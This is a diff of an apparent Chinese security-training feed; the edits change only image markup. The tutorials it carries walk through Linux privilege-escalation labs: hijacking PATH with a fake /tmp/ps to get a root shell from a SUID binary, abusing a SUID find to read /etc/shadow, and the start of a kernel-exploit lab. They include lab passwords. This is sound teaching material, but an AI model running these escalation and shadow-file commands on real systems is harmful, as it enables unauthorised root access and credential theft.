 <div class="highlight"><div class="chroma">
@@ -519,27 +459,23 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ssh admin@202.1.10.57
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-2e73d1a92b86.webp">
-        <img src="/images/security/sec-2e73d1a92b86.webp"
-             alt="使用环境变量劫持提权：1.查找具有SUID权限可执行的文件 配图 3"
-             
-             loading="lazy" decoding="async" width="786" height="184"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-2e73d1a92b86.webp">
+    <img src="/images/security/sec-2e73d1a92b86.webp"
+         alt="使用环境变量劫持提权：1.查找具有SUID权限可执行的文件 配图 3"
+         
+         loading="lazy" decoding="async" width="786" height="184"/>
+</a>
 </p>
 <blockquote>
 <p>注：由单元4中的子任务4.2.2实验中得知202.1.10.57服务器ssh用户名为【admin】，密码为【admin@123】。</p>
 </blockquote>
 <h4 id="3查找具有suid权限可执行的文件">（3）查找具有SUID权限可执行的文件</h4><p>使用cat命令查看/etc/shadow文件内容，发现此用户并无权限查看，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-ed1030a9a997.webp">
-        <img src="/images/security/sec-ed1030a9a997.webp"
-             alt="使用环境变量劫持提权：（3）查找具有SUID权限可执行的文件 配图 4"
-             
-             loading="lazy" decoding="async" width="541" height="106"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-ed1030a9a997.webp">
+    <img src="/images/security/sec-ed1030a9a997.webp"
+         alt="使用环境变量劫持提权：（3）查找具有SUID权限可执行的文件 配图 4"
+         
+         loading="lazy" decoding="async" width="541" height="106"/>
+</a>
 </p>
 <blockquote>
 <p>注：/etc/shadow 目录是用于存储用户密码信息的文件目录。</p>
@@ -553,14 +489,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">find /  -perm -u=s -type f 2&gt;/dev/null
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-378e726d05c9.webp">
-        <img src="/images/security/sec-378e726d05c9.webp"
-             alt="使用环境变量劫持提权：（3）查找具有SUID权限可执行的文件 配图 5"
-             
-             loading="lazy" decoding="async" width="814" height="691"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-378e726d05c9.webp">
+    <img src="/images/security/sec-378e726d05c9.webp"
+         alt="使用环境变量劫持提权：（3）查找具有SUID权限可执行的文件 配图 5"
+         
+         loading="lazy" decoding="async" width="814" height="691"/>
+</a>
 </p>
 <blockquote>
 <p>注：以下为find命令参数详解：</p>
@@ -578,14 +512,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ls -al /usr/demo
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-12081049f2c0.webp">
-        <img src="/images/security/sec-12081049f2c0.webp"
-             alt="使用环境变量劫持提权：（3）查找具有SUID权限可执行的文件 配图 6"
-             
-             loading="lazy" decoding="async" width="730" height="67"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-12081049f2c0.webp">
+    <img src="/images/security/sec-12081049f2c0.webp"
+         alt="使用环境变量劫持提权：（3）查找具有SUID权限可执行的文件 配图 6"
+         
+         loading="lazy" decoding="async" width="730" height="67"/>
+</a>
 </p>
 <p>使用cd命令进入/usr目录，查看/usr目录的文件，发现其中两个文件分别为demo可执行程序，另一个为demo.c源代码文件。执行下述所给出的命令，执行demo程序，可发现该程序执行结果显示为系统进程列表信息，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -596,24 +528,20 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">./demo
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-6ffc9f0212fe.webp">
-        <img src="/images/security/sec-6ffc9f0212fe.webp"
-             alt="使用环境变量劫持提权：（3）查找具有SUID权限可执行的文件 配图 7"
-             
-             loading="lazy" decoding="async" width="1281" height="261"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-6ffc9f0212fe.webp">
+    <img src="/images/security/sec-6ffc9f0212fe.webp"
+         alt="使用环境变量劫持提权：（3）查找具有SUID权限可执行的文件 配图 7"
+         
+         loading="lazy" decoding="async" width="1281" height="261"/>
+</a>
 </p>
 <p>使用cat命令查看demo执行程序源码，可以发现程序会使用system()函数调用执行系统ps命令，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-8dab835be9b7.webp">
-        <img src="/images/security/sec-8dab835be9b7.webp"
-             alt="使用环境变量劫持提权：（3）查找具有SUID权限可执行的文件 配图 8"
-             
-             loading="lazy" decoding="async" width="498" height="229"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-8dab835be9b7.webp">
+    <img src="/images/security/sec-8dab835be9b7.webp"
+         alt="使用环境变量劫持提权：（3）查找具有SUID权限可执行的文件 配图 8"
+         
+         loading="lazy" decoding="async" width="498" height="229"/>
+</a>
 </p>
 <h4 id="2环境变量进行劫持并成功提权">2.环境变量进行劫持并成功提权</h4><p>输入以下命令并按回车，在/tmp目录下创建一个以ps命名的文件，内容为“/bin/bash”，并将其赋予777权限，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -628,24 +556,20 @@
 </span></span><span class="line"><span class="cl">chmod 777 ps
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-a31fd66bae00.webp">
-        <img src="/images/security/sec-a31fd66bae00.webp"
-             alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 9"
-             
-             loading="lazy" decoding="async" width="628" height="91"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-a31fd66bae00.webp">
+    <img src="/images/security/sec-a31fd66bae00.webp"
+         alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 9"
+         
+         loading="lazy" decoding="async" width="628" height="91"/>
+</a>
 </p>
 <p>输入【echo $PATH】命令并按回车，可以发现当前系统环境变量值以“:”进行目录分割，并且优先级从左往右，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-0717f3a2c7dc.webp">
-        <img src="/images/security/sec-0717f3a2c7dc.webp"
-             alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 10"
-             
-             loading="lazy" decoding="async" width="1255" height="64"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-0717f3a2c7dc.webp">
+    <img src="/images/security/sec-0717f3a2c7dc.webp"
+         alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 10"
+         
+         loading="lazy" decoding="async" width="1255" height="64"/>
+</a>
 </p>
 <p>输入以下命令并按回车，将新定义的ps指令文件所在的目录名称加入环境变量值的最前面，这样当ps命令被执行时，会优先前往/tmp目录中寻找具体执行语句，也就等价于ps指令的功能是执行/bin/bash语句。如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -656,24 +580,20 @@
 <pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="k">export</span> <span class="n">PATH</span><span class="o">=/</span><span class="n">tmp</span><span class="p">:</span><span class="o">$</span><span class="n">PATH</span>
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-6724de93c17e.webp">
-        <img src="/images/security/sec-6724de93c17e.webp"
-             alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 11"
-             
-             loading="lazy" decoding="async" width="1318" height="123"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-6724de93c17e.webp">
+    <img src="/images/security/sec-6724de93c17e.webp"
+         alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 11"
+         
+         loading="lazy" decoding="async" width="1318" height="123"/>
+</a>
 </p>
 <p>再次输入【echo $PATH】命令并按回车，查看验证修改结果，如下图所示。
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b2b78973f876.webp">
-        <img src="/images/security/sec-b2b78973f876.webp"
-             alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 12"
-             
-             loading="lazy" decoding="async" width="1318" height="123"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b2b78973f876.webp">
+    <img src="/images/security/sec-b2b78973f876.webp"
+         alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 12"
+         
+         loading="lazy" decoding="async" width="1318" height="123"/>
+</a>
 </p>
 <p>输入以下命令并按回车，目标服务器会使用root权限返回一个运行的bash，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -684,24 +604,20 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">/usr/demo
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-9d0a99bb5798.webp">
-        <img src="/images/security/sec-9d0a99bb5798.webp"
-             alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 13"
-             
-             loading="lazy" decoding="async" width="478" height="84"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9d0a99bb5798.webp">
+    <img src="/images/security/sec-9d0a99bb5798.webp"
+         alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 13"
+         
+         loading="lazy" decoding="async" width="478" height="84"/>
+</a>
 </p>
 <p>再次使用cat命令查看/etc/shadow文件内容，可以查看/etc/shadow文件内容，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-7e5253048dd9.webp">
-        <img src="/images/security/sec-7e5253048dd9.webp"
-             alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 14"
-             
-             loading="lazy" decoding="async" width="814" height="807"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-7e5253048dd9.webp">
+    <img src="/images/security/sec-7e5253048dd9.webp"
+         alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 14"
+         
+         loading="lazy" decoding="async" width="814" height="807"/>
+</a>
 </p>
 <h2 id="实验结论">【实验结论】</h2><p>通过上述实验操作，查看具有SUID并可执行的文件，通过环境变量进行劫持并成功提权，满足实验预期。</p>
 ]]></content:encoded>
@@ -734,92 +650,74 @@ SUID 权限的文件所属者 X 变为 S。</p>
 </ul>
 <h2 id="软件工具">【软件工具】</h2><p>MobaXterm</p>
 <h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-792573ef50fe.webp">
-        <img src="/images/security/sec-792573ef50fe.webp"
-             alt="通过 SUID 提权：【实验拓扑】 配图 1"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="662" height="274"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-792573ef50fe.webp">
+    <img src="/images/security/sec-792573ef50fe.webp"
+         alt="通过 SUID 提权：【实验拓扑】 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="662" height="274"/>
+</a>
 </p>
 <h2 id="实验思路">【实验思路】</h2><ol>
 <li>信息收集。</li>
 <li>提权。</li>
 </ol>
-<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-信息收集">1. 信息收集</h3><h4 id="1-登录拓扑图左侧的攻击端主机用户名密码administratorcom1234双击桌面左侧-mobaxterm-图标打开此工具如图所示">（1） 登录拓扑图左侧的攻击端主机，用户名/密码：administrator/com.1234。双击桌面左侧 MobaXterm 图标，打开此工具，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-7e2d1abcd981.webp">
-        <img src="/images/security/sec-7e2d1abcd981.webp"
-             alt="通过 SUID 提权：（1） 登录拓扑图左侧的攻击端主机，用户名/密码：administrator/com.1234…"
-             
-             loading="lazy" decoding="async" width="1440" height="809"/>
-    </a>
-</div>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-信息收集">1. 信息收集</h3><h4 id="1-登录拓扑图左侧的攻击端主机用户名密码administratorcom1234双击桌面左侧-mobaxterm-图标打开此工具如图所示">（1） 登录拓扑图左侧的攻击端主机，用户名/密码：administrator/com.1234。双击桌面左侧 MobaXterm 图标，打开此工具，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-7e2d1abcd981.webp">
+    <img src="/images/security/sec-7e2d1abcd981.webp"
+         alt="通过 SUID 提权：（1） 登录拓扑图左侧的攻击端主机，用户名/密码：administrator/com.1234…"
+         
+         loading="lazy" decoding="async" width="1440" height="809"/>
+</a>
 </p>
-<h4 id="2-进行-ssh-远程连接-ubuntu-服务端点击上方菜单栏-session弹出-session-settings-对话框单击ssh菜单在-remote-host-右侧文本框内输入目标主机地址192168110选中-specify-username-左侧的单选框在右侧的文本框内输入-mark输入完毕后单击下方-ok-按钮完成设置如图所示">（2） 进行 SSH 远程连接 Ubuntu 服务端。点击上方菜单栏 Session，弹出 Session settings 对话框。单击SSH菜单，在 Remote host *右侧文本框内输入目标主机地址192.168.1.10，选中 Specify username 左侧的单选框，在右侧的文本框内输入 mark，输入完毕后，单击下方 OK 按钮，完成设置，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-827ad1a67385.webp">
-        <img src="/images/security/sec-827ad1a67385.webp"
-             alt="通过 SUID 提权：（2） 进行 SSH 远程连接 Ubuntu 服务端。点击上方菜单栏 Session，弹出 Se…"
-             
-             loading="lazy" decoding="async" width="1440" height="821"/>
-    </a>
-</div>
+<h4 id="2-进行-ssh-远程连接-ubuntu-服务端点击上方菜单栏-session弹出-session-settings-对话框单击ssh菜单在-remote-host-右侧文本框内输入目标主机地址192168110选中-specify-username-左侧的单选框在右侧的文本框内输入-mark输入完毕后单击下方-ok-按钮完成设置如图所示">（2） 进行 SSH 远程连接 Ubuntu 服务端。点击上方菜单栏 Session，弹出 Session settings 对话框。单击SSH菜单，在 Remote host *右侧文本框内输入目标主机地址192.168.1.10，选中 Specify username 左侧的单选框，在右侧的文本框内输入 mark，输入完毕后，单击下方 OK 按钮，完成设置，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-827ad1a67385.webp">
+    <img src="/images/security/sec-827ad1a67385.webp"
+         alt="通过 SUID 提权：（2） 进行 SSH 远程连接 Ubuntu 服务端。点击上方菜单栏 Session，弹出 Se…"
+         
+         loading="lazy" decoding="async" width="1440" height="821"/>
+</a>
 </p>
-<h4 id="3-单击-ok-后切换至命令行界面输入-mark-用户弱密码-123456密码不会显示按下回车后弹出对话框单击-no-按钮不保存密码如图所示远程连接成功如图所示">（3） 单击 OK 后，切换至命令行界面，输入 mark 用户弱密码 123456（密码不会显示），按下回车后弹出对话框，单击 No 按钮不保存密码，如图所示。远程连接成功，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-42966dcf8012.webp">
-        <img src="/images/security/sec-42966dcf8012.webp"
-             alt="通过 SUID 提权：（3） 单击 OK 后，切换至命令行界面，输入 mark 用户弱密码 123456（密码不会显示…"
-             
-             loading="lazy" decoding="async" width="1209" height="526"/>
-    </a>
-</div>
+<h4 id="3-单击-ok-后切换至命令行界面输入-mark-用户弱密码-123456密码不会显示按下回车后弹出对话框单击-no-按钮不保存密码如图所示远程连接成功如图所示">（3） 单击 OK 后，切换至命令行界面，输入 mark 用户弱密码 123456（密码不会显示），按下回车后弹出对话框，单击 No 按钮不保存密码，如图所示。远程连接成功，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-42966dcf8012.webp">
+    <img src="/images/security/sec-42966dcf8012.webp"
+         alt="通过 SUID 提权：（3） 单击 OK 后，切换至命令行界面，输入 mark 用户弱密码 123456（密码不会显示…"
+         
+         loading="lazy" decoding="async" width="1209" height="526"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-88f802c2530f.webp">
-        <img src="/images/security/sec-88f802c2530f.webp"
-             alt="通过 SUID 提权：（3） 单击 OK 后，切换至命令行界面，输入 mark 用户弱密码 123456（密码不会显示…"
-             
-             loading="lazy" decoding="async" width="1237" height="1021"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-88f802c2530f.webp">
+    <img src="/images/security/sec-88f802c2530f.webp"
+         alt="通过 SUID 提权：（3） 单击 OK 后，切换至命令行界面，输入 mark 用户弱密码 123456（密码不会显示…"
+         
+         loading="lazy" decoding="async" width="1237" height="1021"/>
+</a>
 </p>
-<h4 id="4-执行-whoamiid-等命令确定用户-mark-为普通用户其-uid-为-1000uid-大于-499-小于-65535-为普通用户如图所示">（4） 执行 whoami、id 等命令，确定用户 mark 为普通用户，其 UID 为 1000(UID 大于 499 小于 65535 为普通用户)，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-6aef3218ebf9.webp">
-        <img src="/images/security/sec-6aef3218ebf9.webp"
-             alt="通过 SUID 提权：（4） 执行 whoami、id 等命令，确定用户 mark 为普通用户，其 UID 为 100…"
-             
-             loading="lazy" decoding="async" width="742" height="159"/>
-    </a>
-</div>
+<h4 id="4-执行-whoamiid-等命令确定用户-mark-为普通用户其-uid-为-1000uid-大于-499-小于-65535-为普通用户如图所示">（4） 执行 whoami、id 等命令，确定用户 mark 为普通用户，其 UID 为 1000(UID 大于 499 小于 65535 为普通用户)，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-6aef3218ebf9.webp">
+    <img src="/images/security/sec-6aef3218ebf9.webp"
+         alt="通过 SUID 提权：（4） 执行 whoami、id 等命令，确定用户 mark 为普通用户，其 UID 为 100…"
+         
+         loading="lazy" decoding="async" width="742" height="159"/>
+</a>
 </p>
-<h4 id="5-查找具有suid权限的文件执行命令find---user-root--perm--4000--exec-ls--ldb---利用find找到有suid权限suid-按-8-进制为-4的文件并使用-ls-命令列出执行后发现列出了很多文件但和实验原理模块中叙述的所常用的文件对比来看只能用find这个文件进行提权如图所示">（5） 查找具有SUID权限的文件。执行命令find / -user root -perm -4000 -exec ls -ldb {} \ ;，利用find找到有SUID权限（SUID 按 8 进制为 4）的文件并使用 ls 命令列出，执行后发现列出了很多文件，但和【实验原理】模块中叙述的所常用的文件对比来看，只能用find这个文件进行提权，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-a07c9e258aca.webp">
-        <img src="/images/security/sec-a07c9e258aca.webp"
-             alt="通过 SUID 提权：（5） 查找具有SUID权限的文件。执行命令find / -user root -perm -4…"
-             
-             loading="lazy" decoding="async" width="1309" height="790"/>
-    </a>
-</div>
+<h4 id="5-查找具有suid权限的文件执行命令find---user-root--perm--4000--exec-ls--ldb---利用find找到有suid权限suid-按-8-进制为-4的文件并使用-ls-命令列出执行后发现列出了很多文件但和实验原理模块中叙述的所常用的文件对比来看只能用find这个文件进行提权如图所示">（5） 查找具有SUID权限的文件。执行命令find / -user root -perm -4000 -exec ls -ldb {} \ ;，利用find找到有SUID权限（SUID 按 8 进制为 4）的文件并使用 ls 命令列出，执行后发现列出了很多文件，但和【实验原理】模块中叙述的所常用的文件对比来看，只能用find这个文件进行提权，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-a07c9e258aca.webp">
+    <img src="/images/security/sec-a07c9e258aca.webp"
+         alt="通过 SUID 提权：（5） 查找具有SUID权限的文件。执行命令find / -user root -perm -4…"
+         
+         loading="lazy" decoding="async" width="1309" height="790"/>
+</a>
 </p>
 <h3 id="2-提权">2. 提权</h3><h4 id="1-find-文件所属者和所属组都为-root-用户使用-find-命令可以执行其它的系统命令因此可以使用-find-命令运行-whoami-查看当前用户执行命令-cd-tmp切换目录创建任意文件这里执行命令-touch-1创建文件-1">（1） find 文件所属者和所属组都为 root 用户，使用 find 命令可以执行其它的系统命令，因此可以使用 find 命令运行 whoami 查看当前用户。执行命令 cd /tmp，切换目录。创建任意文件，这里执行命令 touch 1，创建文件 1。</h4><p>执行命令 find 1 -exec whoami ;利用 find 命令查找名为 1 的文件，执行 whoami 命令，如图所示，当前用户为 root，
 从而提升权限成功。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-56ab819e4d61.webp">
-        <img src="/images/security/sec-56ab819e4d61.webp"
-             alt="通过 SUID 提权：（1） find 文件所属者和所属组都为 root 用户，使用 find 命令可以执行其它的系统…"
-             
-             loading="lazy" decoding="async" width="658" height="120"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-56ab819e4d61.webp">
+    <img src="/images/security/sec-56ab819e4d61.webp"
+         alt="通过 SUID 提权：（1） find 文件所属者和所属组都为 root 用户，使用 find 命令可以执行其它的系统…"
+         
+         loading="lazy" decoding="async" width="658" height="120"/>
+</a>
 </p>
-<h4 id="2-或者查看-shadow-文件shadow-文件只有-root-用户可以查看有更明显的对比执行命令-cat-etcshadow执行被拒绝再执行命令-find-1--exec-cat-etcshadow-成功查看-shadow-文件如图所示成功提权">（2） 或者查看 shadow 文件（shadow 文件只有 root 用户可以查看）有更明显的对比。执行命令 cat /etc/shadow，执行被拒绝。再执行命令 find 1 -exec cat /etc/shadow ;，成功查看 shadow 文件，如图所示，成功提权。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-7ed773c0135c.webp">
-        <img src="/images/security/sec-7ed773c0135c.webp"
-             alt="通过 SUID 提权：（2） 或者查看 shadow 文件（shadow 文件只有 root 用户可以查看）有更明显的…"
-             
-             loading="lazy" decoding="async" width="1392" height="931"/>
-    </a>
-</div>
+<h4 id="2-或者查看-shadow-文件shadow-文件只有-root-用户可以查看有更明显的对比执行命令-cat-etcshadow执行被拒绝再执行命令-find-1--exec-cat-etcshadow-成功查看-shadow-文件如图所示成功提权">（2） 或者查看 shadow 文件（shadow 文件只有 root 用户可以查看）有更明显的对比。执行命令 cat /etc/shadow，执行被拒绝。再执行命令 find 1 -exec cat /etc/shadow ;，成功查看 shadow 文件，如图所示，成功提权。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-7ed773c0135c.webp">
+    <img src="/images/security/sec-7ed773c0135c.webp"
+         alt="通过 SUID 提权：（2） 或者查看 shadow 文件（shadow 文件只有 root 用户可以查看）有更明显的…"
+         
+         loading="lazy" decoding="async" width="1392" height="931"/>
+</a>
 </p>
 ]]></content:encoded>
     </item>
@@ -840,90 +738,72 @@ SUID 权限的文件所属者 X 变为 S。</p>
 </ul>
 <h2 id="软件工具">【软件工具】</h2><p>SearchSploit</p>
 <h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-799ab986478a.webp">
-        <img src="/images/security/sec-799ab986478a.webp"
-             alt="内核漏洞提权：【实验拓扑】 配图 1"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="888" height="388"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-799ab986478a.webp">
+    <img src="/images/security/sec-799ab986478a.webp"
+         alt="内核漏洞提权：【实验拓扑】 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="888" height="388"/>
+</a>
 </p>
 <h2 id="实验思路">【实验思路】</h2><ol>
 <li>信息收集，收集目标主机当前权限、系统版本与内核版本。</li>
 <li>使用EXP提权。</li>
 </ol>
-<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-信息收集">1. 信息收集</h3><h4 id="1-该信息收集步骤本应使用漏洞攻击方式获取shell权限后进行信息收集但因获取shell的操作过程在之前课程中有详细演示操作且此实验主要目的是进行内核漏洞提权故此步骤变为直接在目标主机中获取相关信息">（1） 该信息收集步骤本应使用漏洞攻击方式获取shell权限后进行信息收集，但因获取shell的操作过程在之前课程中有详细演示操作，且此实验主要目的是进行内核漏洞提权，故此步骤变为直接在目标主机中获取相关信息。</h4><h4 id="2-登录拓扑图右侧的目标主机用户名密码mark123456执行命令whoami查看当前用户为mark如图所示">（2） 登录拓扑图右侧的目标主机，用户名/密码：mark/123456。执行命令whoami，查看当前用户为mark，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-2ada1f8210c8.webp">
-        <img src="/images/security/sec-2ada1f8210c8.webp"
-             alt="内核漏洞提权：（2） 登录拓扑图右侧的目标主机，用户名/密码：mark/123456。执行命令whoami，查看当前用…"
-             
-             loading="lazy" decoding="async" width="934" height="540"/>
-    </a>
-</div>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-信息收集">1. 信息收集</h3><h4 id="1-该信息收集步骤本应使用漏洞攻击方式获取shell权限后进行信息收集但因获取shell的操作过程在之前课程中有详细演示操作且此实验主要目的是进行内核漏洞提权故此步骤变为直接在目标主机中获取相关信息">（1） 该信息收集步骤本应使用漏洞攻击方式获取shell权限后进行信息收集，但因获取shell的操作过程在之前课程中有详细演示操作，且此实验主要目的是进行内核漏洞提权，故此步骤变为直接在目标主机中获取相关信息。</h4><h4 id="2-登录拓扑图右侧的目标主机用户名密码mark123456执行命令whoami查看当前用户为mark如图所示">（2） 登录拓扑图右侧的目标主机，用户名/密码：mark/123456。执行命令whoami，查看当前用户为mark，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-2ada1f8210c8.webp">
+    <img src="/images/security/sec-2ada1f8210c8.webp"
+         alt="内核漏洞提权：（2） 登录拓扑图右侧的目标主机，用户名/密码：mark/123456。执行命令whoami，查看当前用…"
+         
+         loading="lazy" decoding="async" width="934" height="540"/>
+</a>
 </p>
-<h4 id="3-执行命令id查看当前用户mark的uid及giduid和gid为1000确认为普通用户如图所示">（3） 执行命令id，查看当前用户mark的UID及GID。UID和GID为1000，确认为普通用户，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-0a5a7063cc20.webp">
-        <img src="/images/security/sec-0a5a7063cc20.webp"
-             alt="内核漏洞提权：（3） 执行命令id，查看当前用户mark的UID及GID。UID和GID为1000，确认为普通用户，如…"
-             
-             loading="lazy" decoding="async" width="685" height="69"/>
-    </a>
-</div>
+<h4 id="3-执行命令id查看当前用户mark的uid及giduid和gid为1000确认为普通用户如图所示">（3） 执行命令id，查看当前用户mark的UID及GID。UID和GID为1000，确认为普通用户，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-0a5a7063cc20.webp">
+    <img src="/images/security/sec-0a5a7063cc20.webp"
+         alt="内核漏洞提权：（3） 执行命令id，查看当前用户mark的UID及GID。UID和GID为1000，确认为普通用户，如…"
+         
+         loading="lazy" decoding="async" width="685" height="69"/>
+</a>
 </p>
-<h4 id="4-普通用户权限有很多限制因此可以通过内核提权来突破这些限制执行命令uname--r查看内核版本如图所示">（4） 普通用户权限有很多限制，因此可以通过内核提权来突破这些限制。执行命令uname -r，查看内核版本，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-710547b046e6.webp">
-        <img src="/images/security/sec-710547b046e6.webp"
-             alt="内核漏洞提权：（4） 普通用户权限有很多限制，因此可以通过内核提权来突破这些限制。执行命令uname -r，查看内核版…"
-             
-             loading="lazy" decoding="async" width="402" height="61"/>
-    </a>
-</div>
+<h4 id="4-普通用户权限有很多限制因此可以通过内核提权来突破这些限制执行命令uname--r查看内核版本如图所示">（4） 普通用户权限有很多限制，因此可以通过内核提权来突破这些限制。执行命令uname -r，查看内核版本，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-710547b046e6.webp">
+    <img src="/images/security/sec-710547b046e6.webp"
+         alt="内核漏洞提权：（4） 普通用户权限有很多限制，因此可以通过内核提权来突破这些限制。执行命令uname -r，查看内核版…"
+         
+         loading="lazy" decoding="async" width="402" height="61"/>
+</a>
 </p>
-<h4 id="5-确认了内核版本之后查看内核版本信息执行命令cat-etcissue发现系统版本为ubuntu-16043为后面寻找exp进行内核提权做准备如图所示">（5） 确认了内核版本之后，查看内核版本信息。执行命令cat /etc/issue，发现系统版本为Ubuntu 16.04.3，为后面寻找EXP进行内核提权做准备，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-2a6a492f5e87.webp">
-        <img src="/images/security/sec-2a6a492f5e87.webp"
-             alt="内核漏洞提权：（5） 确认了内核版本之后，查看内核版本信息。执行命令cat /etc/issue，发现系统版本为Ubu…"
-             
-             loading="lazy" decoding="async" width="480" height="79"/>
-    </a>
-</div>
